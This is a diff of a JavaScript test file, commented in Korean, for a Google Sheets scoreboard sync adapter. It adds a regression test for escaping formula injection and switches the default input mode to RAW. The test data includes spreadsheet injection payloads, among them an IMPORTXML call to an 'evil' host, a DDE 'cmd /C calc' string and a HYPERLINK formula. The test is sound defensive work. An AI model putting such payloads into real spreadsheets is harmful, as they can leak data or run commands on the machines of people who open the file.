@@ -56,7 +56,7 @@ test("4개 탭 스냅샷 빌더 및 spreadsheets.values.batchUpdate 페이로드
 
   assert.equal(req.method, "POST");
   assert.equal(req.url, "https://sheets.googleapis.com/v4/spreadsheets/sheet_test_123/values:batchUpdate");
-  assert.equal(req.body.valueInputOption, "USER_ENTERED");
+  assert.equal(req.body.valueInputOption, "RAW");
   assert.equal(req.body.data.length, 4);
 
   const ranges = req.body.data.map((d) => d.range);
@@ -67,12 +67,16 @@ test("4개 탭 스냅샷 빌더 및 spreadsheets.values.batchUpdate 페이로드
     "'명예의전당_시상원장'!A1",
   ]);
 
-  // 1) LIVE_이번회차_전광판
+  // 1) LIVE_이번회차_전광판 — 헤더 1행 + 최소 LIVE_BOARD_MIN_ROWS(12) 팀 슬롯 패딩(잔여 행 클리어)
   const liveValues = req.body.data[0].values;
-  assert.equal(liveValues.length, 2);
+  assert.equal(liveValues.length, 1 + sheets.LIVE_BOARD_MIN_ROWS);
   assert.equal(liveValues[1][1], "만두팀");
   assert.equal(liveValues[1][2], 162);
   assert.equal(liveValues[1][9], 7); // 사망감점합 4+3
+  // 2번째 팀 슬롯 이후 패딩 행은 전부 빈 문자열("")로 덮어씌워 잔여 행 제거
+  assert.equal(liveValues[2].length, liveValues[0].length);
+  assert.equal(liveValues[2].every((cell) => cell === ""), true);
+  assert.equal(liveValues[sheets.LIVE_BOARD_MIN_ROWS].every((cell) => cell === ""), true);
 
   // 2) 회차별_매치상세원장
   const matchValues = req.body.data[1].values;
@@ -170,4 +174,44 @@ test("mock fetchImpl 기반 RS256 토큰 발급 + spreadsheets.values.batchUpdat
   // 두 번째 호출은 캐시된 토큰 재사용 (OAuth 재호출 없음)
   await adapter.sync({ liveBoard: SAMPLE_SNAPSHOT.liveBoard });
   assert.equal(requests.length, 3);
+});
+
+test("회귀: 수식 주입(=, +, -, @, \\t, \\r) 이스케이프 + 기본 RAW 모드 + 팀 수 감소 시 LIVE 잔여 행 클리어 패딩", () => {
+  assert.equal(sheets.sanitizeCell("=IMPORTXML(\"http://evil\",\"//a\")"), "'=IMPORTXML(\"http://evil\",\"//a\")");
+  assert.equal(sheets.sanitizeCell("+1+1"), "'+1+1");
+  assert.equal(sheets.sanitizeCell("-cmd|' /C calc'!A0"), "'-cmd|' /C calc'!A0");
+  assert.equal(sheets.sanitizeCell("@SUM(A1:A5)"), "'@SUM(A1:A5)");
+  assert.equal(sheets.sanitizeCell("\t=1+1"), "'\t=1+1");
+  assert.equal(sheets.sanitizeCell("\r=1+1"), "'\r=1+1");
+  // 일반 텍스트 및 숫자(음수 점수 포함)는 원본 그대로 보존
+  assert.equal(sheets.sanitizeCell("GmI_Normal"), "GmI_Normal");
+  assert.equal(sheets.sanitizeCell(-10), -10);
+
+  const req = sheets.buildBatchUpdateRequest({
+    spreadsheetId: "sid_safe",
+    liveBoard: {
+      event: { name: "=HYPERLINK(\"http://bad\",\"click\")" },
+      teams: [
+        { name: "@EvilTeam", rank: 1, total: -10, gameScore: -10, bonus: 0, games: 1, kills: 0, damage: 0, chickens: 0, rows: [] },
+        { name: "+PlusTeam", rank: 2, total: -20, gameScore: -20, bonus: 0, games: 1, kills: 0, damage: 0, chickens: 0, rows: [] },
+      ],
+    },
+    careerTiers: [
+      { key: "k1", ign: "=1+1", games: 4, kills: 8, damage: 1200, teamTopKills: 1 },
+    ],
+    liveBoardMinRows: 6,
+  });
+
+  assert.equal(req.body.valueInputOption, "RAW");
+  const liveRows = req.body.data[0].values;
+  assert.equal(liveRows.length, 7); // 헤더 1 + 6팀 슬롯 (3~6번 슬롯 빈 셀 패딩으로 이전 회차 잔여 행 제거)
+  assert.equal(liveRows[1][1], "'@EvilTeam");
+  assert.equal(liveRows[1][2], -10); // 음수 숫자는 그대로 숫자
+  assert.equal(liveRows[1][13], "'=HYPERLINK(\"http://bad\",\"click\")");
+  assert.equal(liveRows[2][1], "'+PlusTeam");
+  for (let r = 3; r <= 6; r++) {
+    assert.equal(liveRows[r].every((c) => c === ""), true);
+  }
+  const careerRows = req.body.data[1].values;
+  assert.equal(careerRows[1][2], "'=1+1");
 });
